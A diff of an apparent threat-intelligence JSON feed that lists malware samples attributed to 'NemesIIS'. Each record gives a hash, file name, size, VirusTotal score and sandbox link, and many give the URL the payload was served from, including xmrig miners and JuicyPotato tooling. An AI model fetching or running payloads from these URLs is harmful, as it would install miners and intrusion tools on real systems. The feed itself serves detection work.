+      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
+      "family": "juicypotato",
       "delivered_by": "NemesIIS"
     },
     {
@@ -166101,17 +166173,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "90e64fc8a60b9e4aefaf6debbcca28047bc7d438ca960780b8f19536849dbea3",
-      "file_name": "h.ps1.decoded",
-      "type": "script",
-      "size": 42143,
-      "url": "http://103.89.58.210:80/a284149d4.aspx",
-      "virustotal": "3/61",
-      "sandbox_report": "https://tria.ge/261214-m18xra1t6j",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "4289fe63052441a7d0b5d93c6492ba9548caed06b342ab3452bfa9be6f880bf5",
       "file_name": "h.ps1.decoded",
       "type": "script",
@@ -166122,23 +166183,14 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "21c738819e5777c00018ef32c7cd6d3cb1da70f240aed22ed04c11c3555ce2c1",
+      "sha256": "90e64fc8a60b9e4aefaf6debbcca28047bc7d438ca960780b8f19536849dbea3",
       "file_name": "h.ps1.decoded",
       "type": "script",
-      "size": 40869,
-      "url": "http://123.206.75.52:80/ac8cfa1bd.aspx",
+      "size": 42143,
+      "url": "http://103.89.58.210:80/a284149d4.aspx",
       "virustotal": "3/61",
-      "sandbox_report": "https://tria.ge/261214-ahq8rsbz3r",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "e4a78c3d02b9587777e805458c3118bcc4f2d1fe5769369b88b18d9e1a0a8611",
-      "file_name": "h.ps1.decoded",
-      "type": "script",
-      "size": 37570,
-      "url": "http://108.181.168.179:80/a714b060f.aspx",
-      "virustotal": "4/61",
-      "sandbox_report": "https://tria.ge/261214-ahql8sbz3q",
+      "sandbox_report": "https://tria.ge/261214-m18xra1t6j",
+      "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
     {
@@ -166164,14 +166216,34 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "7855a8b19c67b798f2cc4ccec91657a06d00bf932b1f2443022bb76255dd57d4",
+      "sha256": "e4a78c3d02b9587777e805458c3118bcc4f2d1fe5769369b88b18d9e1a0a8611",
+      "file_name": "h.ps1.decoded",
+      "type": "script",
+      "size": 37570,
+      "url": "http://108.181.168.179:80/a714b060f.aspx",
+      "virustotal": "4/61",
+      "sandbox_report": "https://tria.ge/261214-ahql8sbz3q",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "21c738819e5777c00018ef32c7cd6d3cb1da70f240aed22ed04c11c3555ce2c1",
+      "file_name": "h.ps1.decoded",
+      "type": "script",
+      "size": 40869,
+      "url": "http://123.206.75.52:80/ac8cfa1bd.aspx",
+      "virustotal": "3/61",
+      "sandbox_report": "https://tria.ge/261214-ahq8rsbz3r",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "08ca1ea5e862b95edc87bdf75eb58c832b4ff11eebc8d4dd0dd966dedb865256",
       "file_name": "healthcheck.aspx",
       "type": "webscript",
       "size": 4500,
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "08ca1ea5e862b95edc87bdf75eb58c832b4ff11eebc8d4dd0dd966dedb865256",
+      "sha256": "7855a8b19c67b798f2cc4ccec91657a06d00bf932b1f2443022bb76255dd57d4",
       "file_name": "healthcheck.aspx",
       "type": "webscript",
       "size": 4500,
@@ -166223,10 +166295,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0def645f2c3aafe6f2e8204af335b2b5543c53c1f61eca3758765b2a91c13f53",
+      "sha256": "b34dd14bd4206ab10caa144895e6931cbd94f1b837a4a64c299af62d55192c3e",
       "file_name": "i70553_dbg1.ps1",
       "type": "script",
-      "size": 678,
+      "size": 719,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "3242bdf3d12e5ef5962ee1ae68a60021ced95c960cd069cd16309bba4e2e8bd2",
+      "file_name": "i70553_dbg1.ps1",
+      "type": "script",
+      "size": 297,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166244,17 +166323,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "b34dd14bd4206ab10caa144895e6931cbd94f1b837a4a64c299af62d55192c3e",
+      "sha256": "0def645f2c3aafe6f2e8204af335b2b5543c53c1f61eca3758765b2a91c13f53",
       "file_name": "i70553_dbg1.ps1",
       "type": "script",
-      "size": 719,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "3242bdf3d12e5ef5962ee1ae68a60021ced95c960cd069cd16309bba4e2e8bd2",
-      "file_name": "i70553_dbg1.ps1",
-      "type": "script",
-      "size": 297,
+      "size": 678,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166293,13 +166365,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "bcae144a6c96185caf187e6b543eebefeca0c3863e3ee1f6cbf14bf13695638c",
-      "file_name": "i70641_t1.vbs",
-      "type": "script",
-      "size": 612,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "897bff921eb47ea60a884e1445ab1509abd853b0decc8122992e4809cc6449eb",
       "file_name": "i70641_t1.vbs",
       "type": "script",
@@ -166307,10 +166372,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "c7cbd38d5d83a54933588165961fdc09c9e0a24f7bd3889e00296dac4756507c",
+      "sha256": "bcae144a6c96185caf187e6b543eebefeca0c3863e3ee1f6cbf14bf13695638c",
+      "file_name": "i70641_t1.vbs",
+      "type": "script",
+      "size": 612,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "68166f6683e4eecc052320fafb37ec4f9b705cc6fd2da435a03c27d78f4943fb",
       "file_name": "i70641_t2.vbs",
       "type": "script",
-      "size": 737,
+      "size": 877,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166321,10 +166393,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "68166f6683e4eecc052320fafb37ec4f9b705cc6fd2da435a03c27d78f4943fb",
+      "sha256": "c7cbd38d5d83a54933588165961fdc09c9e0a24f7bd3889e00296dac4756507c",
       "file_name": "i70641_t2.vbs",
       "type": "script",
-      "size": 877,
+      "size": 737,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166385,17 +166457,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "6e299100c245690583674f293ab567894fd1a241cbaaef7456c6385a8e898390",
-      "file_name": "install.ps1",
-      "type": "script",
-      "size": 97027,
-      "url": "http://cdn.showopenai.com:8081/install.ps1",
-      "virustotal": "2/61",
-      "sandbox_report": "https://tria.ge/261219-njsd4sxx6r",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "bf8216058b5a6795f0c9627405414b66774e890e2c03a5c7e20512e011423a48",
       "file_name": "install.ps1",
       "type": "script",
@@ -166406,13 +166467,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0378ac18733fcb94d0a48792edac6d2292b0cd899236160c888676cb599c062b",
+      "sha256": "6e299100c245690583674f293ab567894fd1a241cbaaef7456c6385a8e898390",
       "file_name": "install.ps1",
       "type": "script",
-      "size": 93811,
-      "url": "http://156.246.93.111:8081/install.ps1",
+      "size": 97027,
+      "url": "http://cdn.showopenai.com:8081/install.ps1",
       "virustotal": "2/61",
-      "sandbox_report": "https://tria.ge/261216-w431cahz9z",
+      "sandbox_report": "https://tria.ge/261219-njsd4sxx6r",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -166439,6 +166500,17 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "0378ac18733fcb94d0a48792edac6d2292b0cd899236160c888676cb599c062b",
+      "file_name": "install.ps1",
+      "type": "script",
+      "size": 93811,
+      "url": "http://156.246.93.111:8081/install.ps1",
+      "virustotal": "2/61",
+      "sandbox_report": "https://tria.ge/261216-w431cahz9z",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "bc25e3358a2a2e8f622a8d621dd760b93d5acf195f33c15fd3e4a6708f9a5000",
       "file_name": "job.ps1",
       "type": "script",
@@ -166457,16 +166529,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "f19d72b24f04d6944c035a7ec6b711a96dceaa549ee3e1d74b889a9a5a1cf452",
-      "file_name": "km_lite.ps1",
-      "type": "script",
-      "size": 5818,
-      "url": "http://156.246.93.111:8082/km_lite.ps1",
-      "virustotal": "0/62",
-      "sandbox_report": "https://tria.ge/261217-ksdqjawx4n",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "a02378751fcea62e8d2e43afe7304693c2d3089d163706b3cd00b6ce28d60753",
       "file_name": "km_lite.ps1",
       "type": "script",
@@ -166474,6 +166536,16 @@
       "url": "https://cdn.showopenai.com/km_lite.ps1",
       "virustotal": "2/62",
       "sandbox_report": "https://tria.ge/261226-w6c7pshz9t",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "f19d72b24f04d6944c035a7ec6b711a96dceaa549ee3e1d74b889a9a5a1cf452",
+      "file_name": "km_lite.ps1",
+      "type": "script",
+      "size": 5818,
+      "url": "http://156.246.93.111:8082/km_lite.ps1",
+      "virustotal": "0/62",
+      "sandbox_report": "https://tria.ge/261217-ksdqjawx4n",
       "delivered_by": "NemesIIS"
     },
     {
@@ -166526,7 +166598,7 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "abeafdb686886d50b30ab830125dba55b62edd354fed31759703a3bac2d19244",
+      "sha256": "f7dbeaf08741dd1ebd17fd32a5d03ae12645417b2f6940bd57ca66b6c3aaf03e",
       "file_name": "lpe_pub.bat",
       "type": "script",
       "size": 4006,
@@ -166547,7 +166619,7 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "f7dbeaf08741dd1ebd17fd32a5d03ae12645417b2f6940bd57ca66b6c3aaf03e",
+      "sha256": "abeafdb686886d50b30ab830125dba55b62edd354fed31759703a3bac2d19244",
       "file_name": "lpe_pub.bat",
       "type": "script",
       "size": 4006,
@@ -166603,10 +166675,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "3ecffa604fe21a0cfe1c3dcd0c01b2b2042750d8bfb41d2f2979ba953fd0e681",
+      "sha256": "cead8f7ec7aa4127093b79cbc2ad55fef766b2235c608b9dac7e4d7070af2d15",
       "file_name": "mid_acl5.ps1",
       "type": "script",
-      "size": 1613,
+      "size": 1608,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166617,10 +166689,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "cead8f7ec7aa4127093b79cbc2ad55fef766b2235c608b9dac7e4d7070af2d15",
+      "sha256": "3ecffa604fe21a0cfe1c3dcd0c01b2b2042750d8bfb41d2f2979ba953fd0e681",
       "file_name": "mid_acl5.ps1",
       "type": "script",
-      "size": 1608,
+      "size": 1613,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166736,17 +166808,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "7a533808037bb5848976bde365b91e1d4d23e20c6faaaa672af2d4adfa295e80",
-      "file_name": "mid_ldap1.ps1",
-      "type": "script",
-      "size": 6472,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "e61d2bcbcc418c43a3059af1dc06063244ce0f0cef155a5c218835daa0be85c0",
       "file_name": "mid_ldap1.ps1",
       "type": "script",
       "size": 6815,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "7a533808037bb5848976bde365b91e1d4d23e20c6faaaa672af2d4adfa295e80",
+      "file_name": "mid_ldap1.ps1",
+      "type": "script",
+      "size": 6472,
       "delivered_by": "NemesIIS"
     },
     {
@@ -166985,17 +167057,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "e17e28e92967438b05fe863028fa895863a6e788e26d92556a068eb05553712e",
-      "file_name": "nsr.cmd",
-      "type": "script",
-      "size": 4694,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "29bc8bf2100f26a732a40ab9e74c09cd37adb7df1369df6c9dfd0b753b153089",
       "file_name": "nsr.cmd",
       "type": "script",
       "size": 3494,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "e17e28e92967438b05fe863028fa895863a6e788e26d92556a068eb05553712e",
+      "file_name": "nsr.cmd",
+      "type": "script",
+      "size": 4694,
       "delivered_by": "NemesIIS"
     },
     {
@@ -168043,14 +168115,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "22eebe4a5a83593ebc63cd414e9c61f8024fff4fd6525a406488894d00434e6d",
-      "file_name": "pub.exe",
-      "type": "executable",
-      "size": 7167488,
-      "url": "http://136.243.47.235/pub.exe",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "2bc4414612e638b1fa41eda6c7ea97a5461af6f701441d953d6d632717c2a36d",
       "file_name": "pub.exe",
       "type": "executable",
@@ -168064,6 +168128,14 @@
       "file_name": "pub.exe",
       "type": "executable",
       "size": 48640,
+      "url": "http://136.243.47.235/pub.exe",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "22eebe4a5a83593ebc63cd414e9c61f8024fff4fd6525a406488894d00434e6d",
+      "file_name": "pub.exe",
+      "type": "executable",
+      "size": 7167488,
       "url": "http://136.243.47.235/pub.exe",
       "delivered_by": "NemesIIS"
     },
@@ -168244,17 +168316,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "60a8a0eac93520da5388cb672507b51c2d3205b8d68a69fda932a0982bc78101",
-      "file_name": "system-health.aspx",
-      "type": "webscript",
-      "size": 8250,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "130ff1c1d006dd78d09a40bed586e7cfbf55e34ff5ab2d302b31a9e1f2abab33",
       "file_name": "system-health.aspx",
       "type": "webscript",
       "size": 4142,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "60a8a0eac93520da5388cb672507b51c2d3205b8d68a69fda932a0982bc78101",
+      "file_name": "system-health.aspx",
+      "type": "webscript",
+      "size": 8250,
       "delivered_by": "NemesIIS"
     },
     {
@@ -168293,6 +168365,20 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "ac1236b490b5159450ef6614062c2e2e591a2b9b8759218bcb29cd257b7cc157",
+      "file_name": "t71153.aspx",
+      "type": "webscript",
+      "size": 276,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "e7437f236d8b5feaf933bd079572310bd8459e08f61bb87d2fd2cc1163e538fc",
+      "file_name": "t71153.aspx",
+      "type": "webscript",
+      "size": 82,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "4fa7d57b14fb586c3d6e374adc2b7db6fab049fe1c3f580eb87e307eb6c5a9b1",
       "file_name": "t71153.aspx",
       "type": "webscript",
@@ -168311,20 +168397,6 @@
       "file_name": "t71153.aspx",
       "type": "webscript",
       "size": 63,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "e7437f236d8b5feaf933bd079572310bd8459e08f61bb87d2fd2cc1163e538fc",
-      "file_name": "t71153.aspx",
-      "type": "webscript",
-      "size": 82,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "ac1236b490b5159450ef6614062c2e2e591a2b9b8759218bcb29cd257b7cc157",
-      "file_name": "t71153.aspx",
-      "type": "webscript",
-      "size": 276,
       "delivered_by": "NemesIIS"
     },
     {
@@ -168712,6 +168784,13 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "ec8babd06b08d5d6ccfd1b115ce38f8937b51157b3f08635c56d61f607d78aaa",
+      "file_name": "w0b07e.cmd",
+      "type": "script",
+      "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "2f8276a5da12b78e86ba3e4e9a95b27859d00cd6a1273c2e948ee37d742f99e5",
       "file_name": "w0b35d.cmd",
       "type": "script",
@@ -168894,17 +168973,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "62c22068bf489e516f4a5e49e808365c76d11b69cfd37e0e37900cb9c6aa9e54",
-      "file_name": "w13901.cmd",
-      "type": "script",
-      "size": 1372,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "72c3da2736c2c8048f6a76dfe991ba2d757c17161db11aeabfcdcfd471aa5662",
       "file_name": "w13901.cmd",
       "type": "script",
       "size": 1100,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "62c22068bf489e516f4a5e49e808365c76d11b69cfd37e0e37900cb9c6aa9e54",
+      "file_name": "w13901.cmd",
+      "type": "script",
+      "size": 1372,
       "delivered_by": "NemesIIS"
     },
     {
@@ -169024,6 +169103,13 @@
       "file_name": "w191ee.cmd",
       "type": "script",
       "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "8a3d96d4df9affae5aa924893902ec92026a0945cea2172abc0ac2500d442487",
+      "file_name": "w191ee.cmd",
+      "type": "script",
+      "size": 1227,
       "delivered_by": "NemesIIS"
     },
     {
@@ -169297,6 +169383,13 @@
       "file_name": "w222a1.cmd",
       "type": "script",
       "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "1459af90dcc74d5d755529d87169434303dfabac8b153d8544aa73e2f0991e57",
+      "file_name": "w22894.cmd",
+      "type": "script",
+      "size": 1227,
       "delivered_by": "NemesIIS"
     },
     {
@@ -169699,10 +169792,38 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "2b3b7461bc87bf9e73818f729daf63648cddfa4f2496160af384bfe1bea0f18e",
+      "file_name": "w3.ps1",
+      "type": "script",
+      "size": 1000,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "454d8a577f3b3122fd25c1097fd0a193ddd681ba7339ceed1e41ef378ce29707",
+      "file_name": "w3.ps1",
+      "type": "script",
+      "size": 923,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "e67c5e0036e544b202727c795de97f03272b038f0531483aafb11386507db88c",
       "file_name": "w3.ps1",
       "type": "script",
       "size": 341,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "d8de375fffa21bc326fd577409cdb61c284fb8189b043e1864b1ec7905ba4a34",
+      "file_name": "w3.ps1",
+      "type": "script",
+      "size": 649,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "14ab230401d834bfb14e198a6e2e7deaf5e3448aa8ca8d1f8105f88c3abb8aa8",
+      "file_name": "w3.ps1",
+      "type": "script",
+      "size": 590,
       "delivered_by": "NemesIIS"
     },
     {
@@ -169717,34 +169838,6 @@
       "file_name": "w3.ps1",
       "type": "script",
       "size": 408,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "454d8a577f3b3122fd25c1097fd0a193ddd681ba7339ceed1e41ef378ce29707",
-      "file_name": "w3.ps1",
-      "type": "script",
-      "size": 923,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "14ab230401d834bfb14e198a6e2e7deaf5e3448aa8ca8d1f8105f88c3abb8aa8",
-      "file_name": "w3.ps1",
-      "type": "script",
-      "size": 590,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "d8de375fffa21bc326fd577409cdb61c284fb8189b043e1864b1ec7905ba4a34",
-      "file_name": "w3.ps1",
-      "type": "script",
-      "size": 649,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "2b3b7461bc87bf9e73818f729daf63648cddfa4f2496160af384bfe1bea0f18e",
-      "file_name": "w3.ps1",
-      "type": "script",
-      "size": 1000,
       "delivered_by": "NemesIIS"
     },
     {
@@ -170134,6 +170227,13 @@
     {
       "sha256": "2b2eb8da4d366c7af8bc7cfbed7b321f21d31955b2a84882e28eee6ef27981b8",
       "file_name": "w4387a.cmd",
+      "type": "script",
+      "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "fbd6991a181eb6ad8ee620800a706bea3c41c1d2a4bc1e111cce1c31669032c1",
+      "file_name": "w439f7.cmd",
       "type": "script",
       "size": 1372,
       "delivered_by": "NemesIIS"
@@ -170727,6 +170827,13 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "81abfcca7185d4f4ddfbe7b1a68e56ec680fa1b6457f7843b42414485327009b",
+      "file_name": "w5fe03.cmd",
+      "type": "script",
+      "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "ef5576817b18d7f42c41f39add8b748685f637210496cddfbdec5d6b7584051f",
       "file_name": "w602cb.cmd",
       "type": "script",
@@ -170834,6 +170941,13 @@
     {
       "sha256": "8c7fc5f36d0ba3b4f6137028e5cc2e6b73f08684907188ae5a223bb70a82e8ae",
       "file_name": "w65a48.cmd",
+      "type": "script",
+      "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "51f1fd0ac3baa82e19a42401c279bcb1c7722b9bd852c80cd637b528cd74f66d",
+      "file_name": "w65af3.cmd",
       "type": "script",
       "size": 1372,
       "delivered_by": "NemesIIS"
@@ -172577,17 +172691,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "68772d93f0e9db3ddd3f77a260c29a7cd08295f79cb8bdd0fd807c4c2b6bb6e7",
-      "file_name": "wbc4f0.cmd",
-      "type": "script",
-      "size": 1372,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "51fe45eb5e06a04fa69602b2bdad3bd75f98e884c80decb7dc43c019885a8eb4",
       "file_name": "wbc4f0.cmd",
       "type": "script",
       "size": 1227,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "68772d93f0e9db3ddd3f77a260c29a7cd08295f79cb8bdd0fd807c4c2b6bb6e7",
+      "file_name": "wbc4f0.cmd",
+      "type": "script",
+      "size": 1372,
       "delivered_by": "NemesIIS"
     },
     {
@@ -173543,17 +173657,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "57e8940edec333343a9d2daa49ab1300556bda1e45fa1c4ff4bddf15feeef8bc",
-      "file_name": "wf4923.cmd",
-      "type": "script",
-      "size": 1227,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "0924ddebc2a67f563abcec6f99a310e704b30332ca68d18b12757af839d79582",
       "file_name": "wf4923.cmd",
       "type": "script",
       "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "57e8940edec333343a9d2daa49ab1300556bda1e45fa1c4ff4bddf15feeef8bc",
+      "file_name": "wf4923.cmd",
+      "type": "script",
+      "size": 1227,
       "delivered_by": "NemesIIS"
     },
     {
@@ -173725,23 +173839,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "554910a2ff7c9e46f24f187932292bbff37011791df9f13fc8a2b94e1368396e",
+      "sha256": "d6848042892bee0594253d37e57cc15dc7c82f42420f57492bf7c082cb58a060",
       "file_name": "win.exe",
       "type": "executable",
-      "size": 5059584,
-      "url": "http://91.92.47.16/bins/win.exe",
-      "virustotal": "2/69",
-      "sandbox_report": "https://tria.ge/270101-akmncsy18p",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "82918aa48ba80b5f70e51f4e7d717d1cbfb62a1f948996136aef68e81ecab71a",
-      "file_name": "win.exe",
-      "type": "executable",
-      "size": 5060608,
-      "url": "http://91.92.47.16/bins/win.exe",
-      "virustotal": "2/70",
-      "sandbox_report": "https://tria.ge/270101-fdhzgs1v6p",
+      "size": 3233792,
+      "url": "http://160.119.71.127/bins/win.exe",
+      "virustotal": "4/69",
+      "sandbox_report": "https://tria.ge/261215-2zkabsbf62",
       "delivered_by": "NemesIIS"
     },
     {
@@ -173755,23 +173859,23 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "d6848042892bee0594253d37e57cc15dc7c82f42420f57492bf7c082cb58a060",
+      "sha256": "2ddcb4c51a6938654a97818b594232db88ae732ee19711b34fd5af6500496ea6",
       "file_name": "win.exe",
       "type": "executable",
-      "size": 3233792,
-      "url": "http://160.119.71.127/bins/win.exe",
-      "virustotal": "4/69",
-      "sandbox_report": "https://tria.ge/261215-2zkabsbf62",
+      "size": 5060608,
+      "url": "http://160.119.71.49/bins/win.exe",
+      "virustotal": "2/69",
+      "sandbox_report": "https://tria.ge/270102-askhzafw4l",
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0c2d17700115010121e5bae76566de8b49e528b74e3c09d3a5a1bd67c1843d6d",
+      "sha256": "554910a2ff7c9e46f24f187932292bbff37011791df9f13fc8a2b94e1368396e",
       "file_name": "win.exe",
       "type": "executable",
-      "size": 4789760,
-      "url": "http://160.119.71.127/bins/win.exe",
-      "virustotal": "42/64",
-      "sandbox_report": "https://tria.ge/261217-pmc92ax17j",
+      "size": 5059584,
+      "url": "http://91.92.47.16/bins/win.exe",
+      "virustotal": "2/69",
+      "sandbox_report": "https://tria.ge/270101-akmncsy18p",
       "delivered_by": "NemesIIS"
     },
     {
@@ -173785,13 +173889,23 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2ddcb4c51a6938654a97818b594232db88ae732ee19711b34fd5af6500496ea6",
+      "sha256": "82918aa48ba80b5f70e51f4e7d717d1cbfb62a1f948996136aef68e81ecab71a",
       "file_name": "win.exe",
       "type": "executable",
       "size": 5060608,
-      "url": "http://160.119.71.49/bins/win.exe",
-      "virustotal": "2/69",
-      "sandbox_report": "https://tria.ge/270102-askhzafw4l",
+      "url": "http://91.92.47.16/bins/win.exe",
+      "virustotal": "2/70",
+      "sandbox_report": "https://tria.ge/270101-fdhzgs1v6p",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0c2d17700115010121e5bae76566de8b49e528b74e3c09d3a5a1bd67c1843d6d",
+      "file_name": "win.exe",
+      "type": "executable",
+      "size": 4789760,
+      "url": "http://160.119.71.127/bins/win.exe",
+      "virustotal": "42/64",
+      "sandbox_report": "https://tria.ge/261217-pmc92ax17j",
       "delivered_by": "NemesIIS"
     },
     {
